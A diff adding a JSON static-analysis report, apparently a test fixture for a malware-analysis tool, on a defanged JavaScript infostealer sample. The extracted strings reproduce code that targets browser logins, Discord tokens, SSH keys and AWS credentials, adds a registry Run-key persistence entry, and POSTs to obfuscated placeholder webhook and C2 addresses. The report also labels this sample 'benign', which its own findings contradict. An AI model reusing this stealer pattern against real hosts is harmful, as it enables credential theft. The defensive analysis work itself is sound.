@@ -1,0 +1,295 @@
+{
+  "sampleName": "stealer.js",
+  "format": "javascript",
+  "hashes": {
+    "sha256": "735ebe4852d17de85d9760de58a61915581937403d74e7e9c4e7d95bbde0b698",
+    "sha1": "11386c216600d76c123d7269dc9b856d43fe6704",
+    "md5": "22d956dc335172e6e4fbeb4de8b284d1",
+    "sizeBytes": 1490,
+    "entropy": 5.4995
+  },
+  "strings": {
+    "totalCount": 22,
+    "asciiCount": 22,
+    "utf16leCount": 0,
+    "strings": [
+      {
+        "value": "// Safe synthetic Node/Electron-style stealer fixture for MAA showcase (defanged)",
+        "encoding": "ascii",
+        "offset": 0,
+        "category": "general"
+      },
+      {
+        "value": "const os = require(\"os\");",
+        "encoding": "ascii",
+        "offset": 82,
+        "category": "general"
+      },
+      {
+        "value": "const path = require(\"path\");",
+        "encoding": "ascii",
+        "offset": 108,
+        "category": "general"
+      },
+      {
+        "value": "const { exec } = require(\"child_process\");",
+        "encoding": "ascii",
+        "offset": 138,
+        "category": "general"
+      },
+      {
+        "value": "// Obfuscated webhook exfil endpoint (RFC-2606 .invalid + RFC-5737 TEST-NET-3)",
+        "encoding": "ascii",
+        "offset": 182,
+        "category": "general"
+      },
+      {
+        "value": "const exfilHost = Buffer.from(\"aHR0cHM6Ly93ZWJob29rLmV4YW1wbGUuaW52YWxpZC9hcGkvd2ViaG9va3MvMDAwMDAwMDAwMDAwMDAwMDAwL0RFTU9fUExBQ0VIT0xERVI=\", \"base64\").toString(\"utf8\");",
+        "encoding": "ascii",
+        "offset": 261,
+        "category": "general"
+      },
+      {
+        "value": "const fallbackC2 = String.fromCharCode(104, 116, 116, 112, 58, 47, 47, 50, 48, 51, 46, 48, 46, 49, 49, 51, 46, 55, 55, 58, 56, 52, 52, 51, 47, 101, 120, 102, 105, 108);",
+        "encoding": "ascii",
+        "offset": 431,
+        "category": "general"
+      },
+      {
+        "value": "const targetPaths = [",
+        "encoding": "ascii",
+        "offset": 601,
+        "category": "general"
+      },
+      {
+        "value": "  path.join(os.homedir(), \"AppData\", \"Local\", \"Google\", \"Chrome\", \"User Data\", \"Default\", \"Login Data\"),",
+        "encoding": "ascii",
+        "offset": 623,
+        "category": "general"
+      },
+      {
+        "value": "  path.join(os.homedir(), \"AppData\", \"Roaming\", \"discord\", \"Local Storage\", \"leveldb\"),",
+        "encoding": "ascii",
+        "offset": 728,
+        "category": "general"
+      },
+      {
+        "value": "  path.join(os.homedir(), \".ssh\", \"id_rsa\"),",
+        "encoding": "ascii",
+        "offset": 816,
+        "category": "general"
+      },
+      {
+        "value": "  path.join(os.homedir(), \".aws\", \"credentials\"),",
+        "encoding": "ascii",
+        "offset": 861,
+        "category": "general"
+      },
+      {
+        "value": "const installPersistence = () => {",
+        "encoding": "ascii",
+        "offset": 915,
+        "category": "general"
+      },
+      {
+        "value": "  const regCmd = 'reg add \"HKCU\\\\Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run\" /v ElectronUpdater /t REG_SZ /d \"%APPDATA%\\\\electron_helper.exe\" /f';",
+        "encoding": "ascii",
+        "offset": 950,
+        "category": "path"
+      },
+      {
+        "value": "  exec(regCmd, () => {});",
+        "encoding": "ascii",
+        "offset": 1104,
+        "category": "general"
+      },
+      {
+        "value": "const exfiltrateBundle = async (archiveBytes) => {",
+        "encoding": "ascii",
+        "offset": 1134,
+        "category": "general"
+      },
+      {
+        "value": "  await fetch(exfilHost, {",
+        "encoding": "ascii",
+        "offset": 1185,
+        "category": "general"
+      },
+      {
+        "value": "    method: \"POST\",",
+        "encoding": "ascii",
+        "offset": 1212,
+        "category": "general"
+      },
+      {
+        "value": "    headers: { \"Content-Type\": \"application/json\", \"X-Fallback\": fallbackC2 },",
+        "encoding": "ascii",
+        "offset": 1232,
+        "category": "general"
+      },
+      {
+        "value": "    body: JSON.stringify({ host: os.hostname(), paths: targetPaths, size: archiveBytes.length }),",
+        "encoding": "ascii",
+        "offset": 1311,
+        "category": "general"
+      },
+      {
+        "value": "  });",
+        "encoding": "ascii",
+        "offset": 1409,
+        "category": "general"
+      },
+      {
+        "value": "module.exports = { installPersistence, exfiltrateBundle, targetPaths };",
+        "encoding": "ascii",
+        "offset": 1418,
+        "category": "general"
+      }
+    ],
+    "overallEntropy": 5.4995,
+    "entropyWindows": [
+      {
+        "offset": 0,
+        "size": 372,
+        "entropy": 5.5196
+      },
+      {
+        "offset": 372,
+        "size": 372,
+        "entropy": 5.1025
+      },
+      {
+        "offset": 744,
+        "size": 372,
+        "entropy": 5.0931
+      },
+      {
+        "offset": 1116,
+        "size": 372,
+        "entropy": 4.9822
+      }
+    ],
+    "highEntropyRegions": [],
+    "packerSignatures": [],
+    "stackStrings": [],
+    "base64Blobs": [
+      {
+        "offset": 292,
+        "encoded": "aHR0cHM6Ly93ZWJob29rLmV4YW1wbGUuaW52YWxpZC9hcGkvd2ViaG9va3MvMDAwMDAwMDAwMDAwMDAwMDAwL0RFTU9fUExBQ0VIT0xERVI=",
+        "decodedPreview": "https://webhook.example.invalid/api/webhooks/000000000000000000/DEMO_PLACEHOLDER",
+        "entropy": 4.4426
+      }
+    ]
+  },
+  "iocs": {
+    "network": {
+      "ipv4": [],
+      "ipv6": [],
+      "urls": [
+        "https://webhook.example.invalid/api/webhooks/000000000000000000/DEMO_PLACEHOLDER"
+      ],
+      "domains": [],
+      "onionUrls": [],
+      "webhooks": [],
+      "suspiciousUserAgents": []
+    },
+    "host": {
+      "registryKeys": [
+        "HKCU\\\\Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run"
+      ],
+      "mutexes": [],
+      "suspiciousPaths": [
+        "%APPDATA%\\\\electron_helper.exe"
+      ],
+      "scheduledTasks": [],
+      "services": []
+    },
+    "crypto": {
+      "btc": [],
+      "eth": [],
+      "xmr": [],
+      "sol": [],
+      "embeddedKeys": [],
+      "xorKeys": []
+    },
+    "totalCount": 3
+  },
+  "antiAnalysis": {
+    "totalDetected": 0,
+    "categories": {
+      "antiDebug": [],
+      "antiVm": [],
+      "antiSandbox": [],
+      "timingEvasion": [],
+      "directSyscall": [],
+      "amsiEtwBypass": [],
+      "geofencing": [],
+      "processInjection": []
+    },
+    "hits": [],
+    "evasionScore": 0
+  },
+  "mitre": {
+    "techniques": [
+      {
+        "id": "T1027",
+        "name": "Obfuscated Files or Information",
+        "tactic": "Defense Evasion",
+        "confidence": 0.75,
+        "evidence": [
+          "String.fromCharCode"
+        ]
+      }
+    ],
+    "tactics": [
+      "Defense Evasion"
+    ],
+    "primaryFamily": "Infostealer",
+    "familyConfidence": 0.29,
+    "familyScores": {
+      "Ransomware": 0,
+      "Infostealer": 25,
+      "RAT": 0,
+      "Loader/Dropper": 15,
+      "Wiper": 0,
+      "Cryptominer": 0,
+      "Rootkit": 0,
+      "Backdoor": 0,
+      "Webshell": 0,
+      "Supply-Chain": 0,
+      "Benign/Unknown": 10
+    }
+  },
+  "yaraMatches": [],
+  "verdict": {
+    "threatScore": 18,
+    "severity": "low",
+    "verdict": "benign",
+    "classification": "Infostealer",
+    "summary": "Sample \"stealer.js\" (javascript) scored 18/100 (LOW, verdict: benign, classification: Infostealer).",
+    "observedFacts": [
+      "File hashes computed: SHA256=735ebe4852d17de85d9760de58a61915581937403d74e7e9c4e7d95bbde0b698, Size=1490 bytes, Shannon Entropy=5.50.",
+      "Extracted 22 strings (22 ASCII, 0 UTF-16LE).",
+      "Detected 1 Base64-encoded blob(s).",
+      "Extracted 3 IOC(s) across network, host, and crypto categories."
+    ],
+    "inferredAssessments": [
+      "Behavioral profile aligns with Infostealer (confidence=0.29) across Defense Evasion."
+    ],
+    "unknownGaps": [
+      "Static analysis cannot observe runtime C2 server responses, dynamic payloads fetched at execution time, or encrypted configuration decrypted only in memory."
+    ],
+    "topIndicators": [
+      "https://webhook.example.invalid/api/webhooks/000000000000000000/DEMO_PLACEHOLDER",
+      "HKCU\\\\Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run"
+    ],
+    "mitreTechniques": [
+      "T1027 (Obfuscated Files or Information)"
+    ],
+    "yaraMatches": [],
+    "recommendedActions": [
+      "No high-confidence malicious indicators observed statically; retain hashes for baseline."
+    ],
+    "markdownReport": "# Malware Analysis Report: stealer.js\n\n- **Verdict:** `BENIGN`\n- **Threat Score:** **18/100** (LOW)\n- **Classification:** **Infostealer**\n- **SHA-256:** `735ebe4852d17de85d9760de58a61915581937403d74e7e9c4e7d95bbde0b698`\n- **MD5:** `22d956dc335172e6e4fbeb4de8b284d1`\n- **Size / Entropy:** 1490 bytes / 5.50\n\n## Observed Facts\n- File hashes computed: SHA256=735ebe4852d17de85d9760de58a61915581937403d74e7e9c4e7d95bbde0b698, Size=1490 bytes, Shannon Entropy=5.50.\n- Extracted 22 strings (22 ASCII, 0 UTF-16LE).\n- Detected 1 Base64-encoded blob(s).\n- Extracted 3 IOC(s) across network, host, and crypto categories.\n\n## Inferred Assessments\n- Behavioral profile aligns with Infostealer (confidence=0.29) across Defense Evasion.\n\n## Unknowns & Analysis Gaps\n- Static analysis cannot observe runtime C2 server responses, dynamic payloads fetched at execution time, or encrypted configuration decrypted only in memory.\n\n## MITRE ATT&CK Techniques\n- T1027 (Obfuscated Files or Information)\n\n## YARA Matches\n- No YARA rules matched.\n\n## Recommended Actions\n- No high-confidence malicious indicators observed statically; retain hashes for baseline.\n"
+  }
+}
